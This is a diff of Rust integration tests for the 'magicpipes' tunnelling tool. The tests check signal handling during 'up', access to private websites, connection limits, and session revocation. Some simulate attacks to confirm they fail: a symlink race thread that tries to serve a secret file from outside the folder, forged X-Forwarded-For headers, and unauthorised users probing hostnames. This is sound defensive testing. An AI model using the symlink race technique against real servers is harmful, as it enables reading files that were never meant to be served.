+            wrong.push(format!("{what}: never said\n{}", s.agent_log()));
+            continue;
+        }
+        // Read again (after 10 s at least): said once.
+        tokio::time::sleep(Duration::from_secs(11)).await;
+        poke(db).await;
+        tokio::time::sleep(Duration::from_secs(2)).await;
+        if said(&s) != n + 1 {
+            wrong.push(format!("{what}: said {} times", said(&s) - n));
+        }
+        let list: Value = serde_json::from_slice(&s.cli(&["list", "--json"]).await.stdout).unwrap_or(Value::Null);
+        let names: Vec<&str> = list["up"]["apps"].as_array().into_iter().flatten().filter_map(|a| a["name"].as_str()).collect();
+        if names != ["db"] {
+            wrong.push(format!("{what}: the apps changed: {names:?}"));
+        }
+    }
+    let _ = s.cli(&["down"]).await;
+    let _ = s.cli(&["agent", "stop"]).await;
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// 15d-3 review. Ctrl+C or SIGTERM while `up` is still starting (here: the agent waiting for the
+/// server's list, which the server holds back) ends the command at once: it says so, prints nothing
+/// on stdout, and exits with the status a shell reports for a command that signal ended (130,
+/// 143), so `up --detach && …` stops there; and its connection to the agent closes (a death by the
+/// signal itself would have no exit code). The agent, finding nobody to
+/// tell when the list comes, leaves nothing up, attached or `--detach`. The control: the same `up`
+/// not stopped goes up.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn up_stopped_while_starting_ends_at_once_and_leaves_nothing_up() {
+    let (dir, s, ca, server) = up_server("upstop").await;
+    let echo = common::tcp_echo_app().await;
+    s.http(200, &up_answer("mpp_one", "t.test", json!([up_app("db", echo.port)])));
+    let base = ["up", "--no-admin", "--server", server.as_str(), "--ca-cert", ca.to_str().unwrap(), "--api-token", "mpt_tok", "--json"];
+    let said_down = |s: &hostile::HostileServer| s.agent_log().matches("stopped reaching apps").count();
+    let mut wrong = Vec::new();
+    let cases = [("Ctrl+C", libc::SIGINT, false, 130), ("SIGTERM", libc::SIGTERM, false, 143), ("Ctrl+C with --detach", libc::SIGINT, true, 130)];
+    for (n, (what, signal, detach, code)) in cases.into_iter().enumerate() {
+        // From here, `up`'s requests: the command's trade of its token and its list, then the
+        // agent's, which waits.
+        let (before, downs) = (s.requests.lock().unwrap().len(), said_down(&s));
+        s.hold_after(Some(before + 2));
+        let (out, err) = (dir.join(format!("out{n}")), dir.join(format!("err{n}")));
+        let mut args = base.to_vec();
+        if detach {
+            args.push("--detach");
+        }
+        let mut child = tokio::process::Command::new(common::bin("magicpipes"))
+            .args(&args)
+            .envs(s.vars())
+            .env_remove("MAGICPIPES_TOKEN")
+            .stdin(std::process::Stdio::null())
+            .stdout(std::fs::File::create(&out).unwrap())
+            .stderr(std::fs::File::create(&err).unwrap())
+            .kill_on_drop(true)
+            .spawn()
+            .unwrap();
+        let mut held = false;
+        for _ in 0..300 {
+            if s.requests.lock().unwrap().len() > before + 2 {
+                held = true;
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(100)).await;
+        }
+        if !held {
+            wrong.push(format!("{what}: the agent never asked for the list: {:?}", s.requests.lock().unwrap()));
+        }
+        // SAFETY: a signal to the command this test started, still running (`kill_on_drop`).
+        unsafe { libc::kill(child.id().unwrap() as i32, signal) };
+        let status = tokio::time::timeout(Duration::from_secs(10), child.wait()).await;
+        let (text, printed) = (std::fs::read_to_string(&err).unwrap_or_default(), std::fs::read(&out).unwrap_or_default());
+        match status {
+            Ok(Ok(st)) if st.code() == Some(code) && printed.is_empty() && text.contains("Stopped before the apps were up") => {}
+            other => wrong.push(format!("{what}: didn't end at once with {code}, as stopped: {other:?} {text} {}", String::from_utf8_lossy(&printed))),
+        }
+        // The list comes now: the agent, nobody listening, goes down again.
+        s.hold_after(None);
+        let mut down = false;
+        for _ in 0..300 {
+            if said_down(&s) > downs {
+                down = true;
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(100)).await;
+        }
+        let list: Value = serde_json::from_slice(&s.cli(&["list", "--json"]).await.stdout).unwrap_or(Value::Null);
+        if !down || !list["up"].is_null() {
+            wrong.push(format!("{what}: the agent kept it up: {}\n{}", list["up"], s.agent_log()));
+        }
+        let _ = s.cli(&["down"]).await;
+    }
+    // The control.
+    let mut args = base.to_vec();
+    args.push("--detach");
+    let out = s.cli(&args).await;
+    let up = out.status.success().then(|| up_at(&out, "db"));
+    let _ = s.cli(&["down"]).await;
+    let _ = s.cli(&["agent", "stop"]).await;
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(up.is_some(), "the control: up not stopped goes up: {out:?}");
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
 
 // ---- T05: the open findings from T04 --------------------------------------------------------------
@@ -5444,7 +5860,7 @@ async fn a_cookie_from_a_names_earlier_tunnel_names_nobody_on_the_next() {
     assert_eq!(env.tunnel_get(&app, "/", &cookie, true).await.body, format!("alice path=/ user={}", cast.carol.email), "the control");
     assert!(cast.cli(&env, &cast.laptop_a, &["remove", "app"]).await.status.success());
     release_name(&env, &cast.admin, "app").await;
-    let mallorys = cast.add(&env, &cast.laptop_m, &[&mallory_app.port.to_string(), "--name", "app", "--private"]).await;
+    let mallorys = cast.add(&env, &cast.laptop_m, &[&mallory_app.port.to_string(), "--name", "app", "--protected"]).await;
     assert_eq!(hostname(mallorys["public_url"].as_str().unwrap()), app);
     let mut wrong = Vec::new();
     for html in [true, false] {
@@ -5672,37 +6088,58 @@ async fn nothing_outside_a_served_folder_or_hidden_in_it_reaches_a_visitor() {
             wrong.push(format!("POST {selection}: {s}"));
         }
     }
-    // Someone who can write to the folder flips a name between a file and a symlink out of it.
+    // Someone who can write to the folder flips a name between a file and a symlink out of it, as
+    // fast as it can. Every other time the file stays 200 µs: the agent must resolve the name and
+    // open it while it is a file, and a file of a few microseconds, on a fast machine, can be gone
+    // before both are done, which left the control to luck (none of 200 once on a Linux runner).
     let stop = std::sync::Arc::new(std::sync::atomic::AtomicBool::new(false));
+    let flips = std::sync::Arc::new(std::sync::atomic::AtomicU64::new(0));
     let flipper = {
-        let (site, outside, stop) = (site.clone(), env.root.join("outside.txt"), stop.clone());
+        let (site, outside, stop, flips) = (site.clone(), env.root.join("outside.txt"), stop.clone(), flips.clone());
         std::thread::spawn(move || {
             let (file, link, name) = (site.join("race.file"), site.join("race.link"), site.join("race.txt"));
             while !stop.load(std::sync::atomic::Ordering::Relaxed) {
+                let n = flips.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
                 let _ = std::fs::write(&file, "RACE-OK");
                 let _ = std::fs::rename(&file, &name);
+                if n % 2 == 1 {
+                    std::thread::sleep(Duration::from_micros(200));
+                }
                 let _ = std::fs::remove_file(&link);
                 let _ = symlink(&outside, &link);
                 let _ = std::fs::rename(&link, &name);
             }
         })
     };
-    let mut served = 0;
-    for _ in 0..200 {
+    // At least 200 requests, and on until both a file and a refusal have been seen (at most 2,000):
+    // the control is that the flip really happened while Eve was asking.
+    let (mut asked, mut served, mut refused) = (0, 0, 0);
+    let mut other: std::collections::BTreeMap<String, usize> = Default::default();
+    let flips_before = flips.load(std::sync::atomic::Ordering::Relaxed);
+    while asked < 200 || ((served == 0 || refused == 0) && asked < 2000) {
+        asked += 1;
         let mut tls = env.connect(&host, p).await;
         let _ = tls.write_all(format!("GET /race.txt HTTP/1.1\r\nHost: {host}:{p}\r\nConnection: close\r\n\r\n").as_bytes()).await;
         let mut out = Vec::new();
-        let _ = tokio::time::timeout(Duration::from_secs(10), tokio::io::AsyncReadExt::read_to_end(&mut tls, &mut out)).await;
+        let read = tokio::time::timeout(Duration::from_secs(10), tokio::io::AsyncReadExt::read_to_end(&mut tls, &mut out)).await;
         let text = String::from_utf8_lossy(&out);
-        served += usize::from(text.contains("RACE-OK"));
         if text.contains("OUTSIDE-SECRET") {
             wrong.push("a name flipped to a symlink mid-request served the file outside".into());
             break;
         }
+        match (&read, statuses(&text).first()) {
+            (Ok(Ok(_)), Some(200)) if text.contains("RACE-OK") => served += 1,
+            (Ok(Ok(_)), Some(404)) => refused += 1,
+            (Err(_), _) => *other.entry("timed out".into()).or_default() += 1,
+            (Ok(Err(e)), _) => *other.entry(format!("{:?}", e.kind())).or_default() += 1,
+            (Ok(Ok(_)), s) => *other.entry(format!("status {s:?}")).or_default() += 1,
+        }
     }
+    let flipped = flips.load(std::sync::atomic::Ordering::Relaxed) - flips_before;
     stop.store(true, std::sync::atomic::Ordering::Relaxed);
     flipper.join().unwrap();
-    assert!(served > 0, "the control: the flipped name was served as a file at times");
+    let seen = format!("{asked} requests, {flipped} flips: {served} served the file, {refused} refused, others {other:?}");
+    assert!(served > 0 && refused > 0, "the control: the flipped name was served as a file at times, and refused at others: {seen}");
     let _ = env.cli(&["agent", "stop"]).await;
     assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
@@ -8018,4 +8455,268 @@ async fn every_session_ended_by_an_io_error_is_logged_as_failed() {
     println!("LR-57: {ended} sessions ended by a reset; `agent connection failed` logged {logged} times; the last: {last}");
     assert_eq!(ended, 100, "the control: each of the 100 sessions was attached and ended");
     assert_eq!(logged, 100, "of 100 sessions ended by a reset, the server logged `agent connection failed` {logged} times");
+}
+
+/// HTTP/1.1 on a stream, as a browser speaks it.
+type Sender = hyper::client::conn::http1::SendRequest<http_body_util::Full<bytes::Bytes>>;
+
+/// A connection to a website through `magicpipes up` (step 15d-2), made as the client makes it: the
+/// connect upgrade with `pass` for `name` (from `xff`, which the server believes of the trusted proxy
+/// this test is), then TLS inside to `sni`, trusting `roots`. What refused it, otherwise.
+async fn through_up(env: &Env, pass: &str, name: &str, sni: &str, roots: &[&str]) -> Result<tokio_rustls::client::TlsStream<entry::Tls>, String> {
+    use rustls_pki_types::pem::PemObject;
+    let auth = format!("Bearer {pass}");
+    let outer = entry::connect(env, name, &[("Authorization", &auth), ("X-Forwarded-For", "198.51.100.7")]).await.map_err(|(s, b)| format!("{s} {b}"))?;
+    let mut store = rustls::RootCertStore::empty();
+    for pem in roots {
+        for c in rustls_pki_types::CertificateDer::pem_slice_iter(pem.as_bytes()) {
+            store.add(c.unwrap()).unwrap();
+        }
+    }
+    let tls = rustls::ClientConfig::builder_with_provider(std::sync::Arc::new(rustls::crypto::ring::default_provider()))
+        .with_safe_default_protocol_versions()
+        .unwrap()
+        .with_root_certificates(store)
+        .with_no_client_auth();
+    let server = rustls_pki_types::ServerName::try_from(sni.to_string()).unwrap();
+    match tokio::time::timeout(Duration::from_secs(20), tokio_rustls::TlsConnector::from(std::sync::Arc::new(tls)).connect(server, outer)).await {
+        Ok(Ok(s)) => Ok(s),
+        Ok(Err(e)) => Err(format!("handshake: {e}")),
+        Err(_) => Err("handshake: no answer".into()),
+    }
+}
+
+async fn http_over<S: tokio::io::AsyncRead + tokio::io::AsyncWrite + Unpin + Send + 'static>(s: S) -> Sender {
+    let (sender, conn) = hyper::client::conn::http1::handshake(hyper_util::rt::TokioIo::new(s)).await.unwrap();
+    tokio::spawn(async move {
+        let _ = conn.with_upgrades().await;
+    });
+    sender
+}
+
+/// An answer as two answers are compared: status, every header but `date`, and body.
+async fn answer_of(sender: &mut Sender, method: &str, host: &str, path: &str, headers: &[(&str, &str)]) -> String {
+    let mut b = http::Request::builder().method(method).uri(path).header(http::header::HOST, host);
+    for (k, v) in headers {
+        b = b.header(*k, *v);
+    }
+    let body = if method == "POST" { "code=whatever" } else { "" };
+    let req = b.body(http_body_util::Full::new(bytes::Bytes::from(body))).unwrap();
+    match tokio::time::timeout(Duration::from_secs(20), sender.send_request(req)).await {
+        Ok(Ok(resp)) => {
+            let status = resp.status();
+            let mut seen: Vec<String> =
+                resp.headers().iter().filter(|(k, _)| **k != http::header::DATE).map(|(k, v)| format!("{k}: {}", v.to_str().unwrap_or("?"))).collect();
+            seen.sort();
+            let body = common::body(resp, path).await;
+            format!("{status}\n{}\n\n{}", seen.join("\n"), String::from_utf8_lossy(&body))
+        }
+        Ok(Err(e)) => format!("error: {e}"),
+        Err(_) => "no answer".into(),
+    }
+}
+
+/// The public listener's answer for `host`, trusting `ca`: as [`answer_of`], or why there was none.
+async fn public_answer(env: &Env, ca: &str, host: &str, method: &str, path: &str, headers: &[(&str, &str)]) -> String {
+    match env.connect_trusting(ca, host, env.https_port).await {
+        Ok(tls) => answer_of(&mut http_over(tls).await, method, &format!("{host}:{}", env.https_port), path, headers).await,
+        Err(e) => format!("no handshake: {e}"),
+    }
+}
+
+/// The connect upgrade's refusal of `name` with `pass`, the name written as `{ID}`.
+async fn connect_refusal(env: &Env, pass: &str, name: &str) -> String {
+    match entry::connect_with(env, pass, name).await {
+        Ok(_) => format!("{name}: opened"),
+        Err((status, body)) => {
+            let body = body.lines().filter(|l| !l.to_ascii_lowercase().starts_with("date:")).collect::<Vec<_>>().join("\n");
+            without(&format!("{status} {body}"), &[name])
+        }
+    }
+}
+
+/// Step 15d-2. Alice's website on a private name, shared with `team:a`, is reached only through
+/// `magicpipes up`: Carol's connect pass and TLS inside to its hostname get her the application,
+/// which learns who she is and the address `connect` found, never one written inside; other sites
+/// may link to it and nothing else. Everything else answers as for a name nobody has: the public
+/// listener (signed in or not, its own sign-in paths included), the management host's sign-in, an
+/// inner handshake to another name, another host on her connection, Mallory and Bob, who have no
+/// tag that lets them in, and her pass after "sign out everywhere". Her 65th connection is refused,
+/// and a WebSocket she holds ends when `team:a` is taken from her.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn a_private_website_answers_only_through_up() {
+    use futures_util::{SinkExt, StreamExt};
+    use tokio_tungstenite::tungstenite::Message;
+    // As `server()`, with an authority for the private names: the development CA vouches only for
+    // the server's own, and nothing is ordered publicly for a private one.
+    let env = Env::with_settings(Tls::DevCa, "trusted_proxies = [\"127.0.0.1/32\"]", "[[tls.authorities]]\ndomain = \"home.example\"\n").await;
+    let cast = Cast::new(&env).await;
+    let body = json!({ "hostname": "*.home.example", "owner_user_id": cast.alice.id, "private": true });
+    let (s, v) = env.api_json("POST", "/api/v1/hostnames", Some(&cast.admin), body).await;
+    assert_eq!(s, StatusCode::CREATED, "{v}");
+    let (app, ws_app, open) = (common::http_app(std::sync::Arc::new(tokio::sync::Notify::new())).await, common::ws_echo_app().await, CountingApp::start("open").await);
+    let port = app.port.to_string();
+    let wiki = cast.add(&env, &cast.laptop_a, &[&port, "--hostname", "wiki.home.example", "--tag", TEAM_A]).await;
+    assert_eq!((wiki["visibility"].as_str(), wiki["up_only"].as_bool(), wiki["public_url"].as_str()), (Some("private"), Some(true), Some("https://wiki.home.example")), "{wiki}");
+    // Said in words when added again, as a person adds it.
+    let out = cast.cli(&env, &cast.laptop_a, &["add", &port, "--hostname", "wiki.home.example", "--tag", TEAM_A]).await;
+    let text = String::from_utf8_lossy(&out.stdout).into_owned();
+    assert!(out.status.success() && text.contains("wiki is private: open https://wiki.home.example while magicpipes up is running."), "{text}");
+    let list = cast.cli(&env, &cast.laptop_a, &["list", "--json"]).await;
+    let list: Value = serde_json::from_slice(&list.stdout).unwrap();
+    let listed = list["tunnels"].as_array().unwrap().iter().find(|t| t["name"] == "wiki").cloned().unwrap();
+    assert_eq!(listed["visibility"], "private", "{list}");
+    cast.add(&env, &cast.laptop_a, &[&ws_app.port.to_string(), "--hostname", "live.home.example", "--tag", TEAM_A]).await;
+    let public_host = hostname(cast.add(&env, &cast.laptop_a, &[&open.port.to_string(), "--name", "qsitez", "--public"]).await["public_url"].as_str().unwrap());
+    let signed_in_site = hostname(cast.add(&env, &cast.laptop_a, &[&open.port.to_string(), "--name", "qwikiz", "--tag", TEAM_A]).await["public_url"].as_str().unwrap());
+    let (_, v) = env.api("GET", "/api/v1/authorities", Some(&cast.admin)).await;
+    let home_ca = v["authorities"][0]["pem"].as_str().expect("the authority for home.example").to_string();
+    let mut wrong = Vec::new();
+
+    // Carol, through `up`: the application, told who she is.
+    let carol = entry::pass(&env, &cast.carol.api).await.expect("a pass");
+    let mut s = http_over(through_up(&env, &carol, "wiki", "wiki.home.example", &[&home_ca]).await.expect("the control: Carol reaches wiki")).await;
+    let whoami = answer_of(&mut s, "GET", "wiki.home.example", "/whoami", &[]).await;
+    assert!(whoami.starts_with("200") && whoami.ends_with(&format!("user={} id={} cookie=", cast.carol.email, cast.carol.id)), "{whoami}");
+    // The address `connect` found, whatever is written inside (127.0.0.1 is a trusted proxy here).
+    let forwarded = answer_of(&mut s, "GET", "wiki.home.example", "/forwarded", &[("x-forwarded-for", "203.0.113.9")]).await;
+    assert!(forwarded.ends_with("\n\n198.51.100.7"), "a forged X-Forwarded-For was believed: {forwarded}");
+    // Another site may link to it, and load nothing of it.
+    let image = [("sec-fetch-site", "cross-site"), ("sec-fetch-mode", "no-cors"), ("sec-fetch-dest", "image")];
+    let link = [("sec-fetch-site", "cross-site"), ("sec-fetch-mode", "navigate"), ("sec-fetch-dest", "document")];
+    assert!(answer_of(&mut s, "GET", "wiki.home.example", "/", &image).await.starts_with("403"), "a cross-site image");
+    assert!(answer_of(&mut s, "GET", "wiki.home.example", "/", &link).await.starts_with("200"), "a cross-site link");
+    // Its own paths are nobody's on this connection: a plain not-found, never the application's.
+    for path in ["/.magicpipes/callback", "/.magicpipes/logout"] {
+        let got = answer_of(&mut s, "GET", "wiki.home.example", path, &[]).await;
+        assert!(got.starts_with("404") && got.contains("x-magicpipes-error: not_found"), "{path}: {got}");
+    }
+    // Never another host on it, public or not: as a name nobody has.
+    let nobody = answer_of(&mut s, "GET", "nobody.home.example", "/", &[]).await;
+    for host in [public_host.as_str(), &signed_in_site, "live.home.example"] {
+        let got = answer_of(&mut s, "GET", host, "/", &[]).await;
+        if got != nobody {
+            wrong.push(format!("{host} on wiki's connection: {got}\nnobody: {nobody}"));
+        }
+    }
+    assert!(answer_of(&mut s, "GET", "wiki.home.example", "/", &[]).await.starts_with("200"), "the control: still wiki");
+    drop(s);
+    // Inside, TLS only to its own hostname: any other name's handshake is a name nobody has.
+    let refused = |r: Result<_, String>| r.err().unwrap_or_else(|| "opened".into());
+    let unknown = refused(through_up(&env, &carol, "wiki", "nobody.home.example", &[&home_ca]).await);
+    for sni in [public_host.as_str(), env.mgmt_host.as_str(), "live.home.example"] {
+        let got = refused(through_up(&env, &carol, "wiki", sni, &[&home_ca]).await);
+        if got != unknown || !got.starts_with("handshake") {
+            wrong.push(format!("an inner handshake to {sni}: {got}, against {unknown}"));
+        }
+    }
+    // Mallory and Bob have no tag that lets them in: a name nobody has (`nope`, as long as `wiki`).
+    for who in [&cast.mallory, &cast.bob] {
+        let pass = entry::pass(&env, &who.api).await.unwrap();
+        let (got, ghost) = (connect_refusal(&env, &pass, "wiki").await, connect_refusal(&env, &pass, "nope").await);
+        if got != ghost || !got.starts_with("404") {
+            wrong.push(format!("{}: {got}, against {ghost}", who.email));
+        }
+    }
+    // The management host's sign-in for it, as for a name nobody has.
+    let ask = |host: &'static str| {
+        let (env, cookie) = (&env, cast.carol.cookie.clone());
+        async move {
+            let r = env.ui(&format!("/auth/tunnel?host={host}&state=statestatestatestatestate&return=/"), Some(&cookie), None).await;
+            (r.status, r.location, r.html.replace(host, "{HOST}"))
+        }
+    };
+    let (got, none) = (ask("wiki.home.example").await, ask("nobody.home.example").await);
+    if got != none {
+        wrong.push(format!("the management host's sign-in tells wiki apart: {got:?} against {none:?}"));
+    }
+
+    // The public listener: no certificate of its own, as for a name nobody has; then, with a
+    // certificate for every name under the domain, the same answers, signed in or not.
+    for host in ["wiki.home.example", "nobody.home.example"] {
+        assert!(env.try_connect(host, env.https_port).await.is_err(), "{host}");
+    }
+    let (provided_ca, chain, key) = common::own_certificate(&["*.home.example"], None);
+    let csrf_root = env.ui("/settings", Some(&cast.root.cookie), None).await.csrf();
+    let made = env.ui("/settings/certificates/new", Some(&cast.root.cookie), Some(&[("csrf", &csrf_root), ("chain", &chain), ("key", &key)])).await;
+    assert_eq!(made.location.as_deref(), Some("/settings?done=certificate-added"), "{}", made.html);
+    let cookie = tunnel_cookie(&env, &signed_in_site, &cast.carol.cookie).await.expect("the control: Carol's cookie for qwikiz");
+    let cookies = format!("{cookie}; {}", cast.carol.cookie);
+    for (path, method) in [("/", "GET"), ("/whoami", "GET"), ("/.magicpipes/callback", "GET"), ("/.magicpipes/callback", "POST"), ("/.magicpipes/callback.js", "GET"), ("/.magicpipes/logout", "GET")] {
+        for headers in [vec![], vec![("cookie", cookies.as_str())], vec![("cookie", cookies.as_str()), ("accept", "text/html")]] {
+            let got = public_answer(&env, &provided_ca, "wiki.home.example", method, path, &headers).await;
+            let none = public_answer(&env, &provided_ca, "nobody.home.example", method, path, &headers).await;
+            if got != none || got.starts_with("no handshake") {
+                wrong.push(format!("public {method} {path} {headers:?}: {got}\nnobody: {none}"));
+            }
+        }
+    }
+    // Through `up`, TLS inside still works, now with the certificate brought for the domain.
+    assert!(through_up(&env, &carol, "wiki", "wiki.home.example", &[&home_ca, &provided_ca]).await.is_ok(), "the control after the certificate");
+
+    // Her 65th connection is refused; Alice, the control, still connects; one let go makes room.
+    // Eight at a time: a burst of 64 new connections at once makes the management listener ask
+    // the idlest to give way, which isn't what's tested here. Each holds its place unused for the
+    // inner handshake's 10 seconds.
+    let mut held = Vec::new();
+    for _ in 0..8 {
+        held.extend(futures_util::future::join_all((0..8).map(|_| entry::connect_with(&env, &carol, "wiki"))).await);
+    }
+    let opened = held.iter().filter(|r| r.is_ok()).count();
+    let sixty_fifth = entry::connect_with(&env, &carol, "wiki").await.err().map(|(s, b)| (s, b.contains("busy")));
+    assert_eq!((opened, sixty_fifth), (64, Some((409, true))), "64 open, then refused as busy");
+    let alice = entry::pass(&env, &cast.alice.api).await.unwrap();
+    assert!(through_up(&env, &alice, "wiki", "wiki.home.example", &[&home_ca, &provided_ca]).await.is_ok(), "the control: Alice");
+    held.truncate(63);
+    env.eventually("a place again", Duration::from_secs(20), || async { entry::connect_with(&env, &carol, "wiki").await.is_ok() }).await;
+    drop(held);
+
+    // A WebSocket she holds ends when the tag is taken from her; then it's a name nobody has.
+    let roots = [home_ca.as_str(), provided_ca.as_str()];
+    let tls = through_up(&env, &carol, "live", "live.home.example", &roots).await.expect("the control: live");
+    let (mut ws, _) = tokio_tungstenite::client_async("wss://live.home.example/", tls).await.expect("the control: a WebSocket");
+    ws.send(Message::text("hello")).await.unwrap();
+    let echoed = tokio::time::timeout(Duration::from_secs(10), ws.next()).await.ok().flatten().and_then(Result::ok);
+    assert_eq!(echoed, Some(Message::text("hello")), "the control: it echoes");
+    // And a connection to wiki she holds, which signing out everywhere ends.
+    let mut kept = http_over(through_up(&env, &carol, "wiki", "wiki.home.example", &roots).await.unwrap()).await;
+    assert!(answer_of(&mut kept, "GET", "wiki.home.example", "/", &[]).await.starts_with("200"));
+    let carol_api = format!("/api/v1/users/{}", cast.carol.id);
+    assert!(env.api_json("PATCH", &carol_api, Some(&cast.admin), json!({ "tags": [TEAM_B] })).await.0.is_success());
+    let until = std::time::Instant::now() + Duration::from_secs(20);
+    let mut ended = false;
+    while !ended && std::time::Instant::now() < until {
+        ended = ws.send(Message::text("still?")).await.is_err()
+            || matches!(tokio::time::timeout(Duration::from_secs(2), ws.next()).await, Ok(None | Some(Err(_)) | Some(Ok(Message::Close(_)))));
+    }
+    if !ended {
+        wrong.push("the WebSocket stayed open after team:a was taken from Carol".into());
+    }
+    let (got, ghost) = (connect_refusal(&env, &carol, "live").await, connect_refusal(&env, &carol, "nope").await);
+    if got != ghost {
+        wrong.push(format!("without the tag: {got}, against {ghost}"));
+    }
+    // Losing the tag ended her connection to wiki too.
+    let gone = answer_of(&mut kept, "GET", "wiki.home.example", "/", &[]).await;
+    if gone.starts_with("200") {
+        wrong.push(format!("her connection to wiki outlived the tag: {gone}"));
+    }
+    assert!(env.api_json("PATCH", &carol_api, Some(&cast.admin), json!({ "tags": [TEAM_A, TEAM_B] })).await.0.is_success());
+
+    // Signing out everywhere ends her connection, and her pass from before is a name nobody has.
+    let mut kept = http_over(through_up(&env, &carol, "wiki", "wiki.home.example", &roots).await.expect("the control: with the tag back")).await;
+    assert!(answer_of(&mut kept, "GET", "wiki.home.example", "/", &[]).await.starts_with("200"));
+    let t = magicpipes_core::unix_now();
+    env.eventually("the next second", Duration::from_secs(5), || async { magicpipes_core::unix_now() > t }).await;
+    let r = env.ui("/account/logout-everywhere", Some(&cast.carol.cookie), Some(&[("csrf", &csrf(&env, &cast.carol.cookie).await)])).await;
+    assert!(r.status.is_redirection() || r.status.is_success(), "{}", r.status);
+    let gone = answer_of(&mut kept, "GET", "wiki.home.example", "/", &[]).await;
+    if gone.starts_with("200") {
+        wrong.push(format!("her connection outlived signing out everywhere: {gone}"));
+    }
+    let (got, ghost) = (connect_refusal(&env, &carol, "wiki").await, connect_refusal(&env, &carol, "nope").await);
+    if got != ghost || got.starts_with("101") {
+        wrong.push(format!("a pass from before signing out everywhere: {got}, against {ghost}"));
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
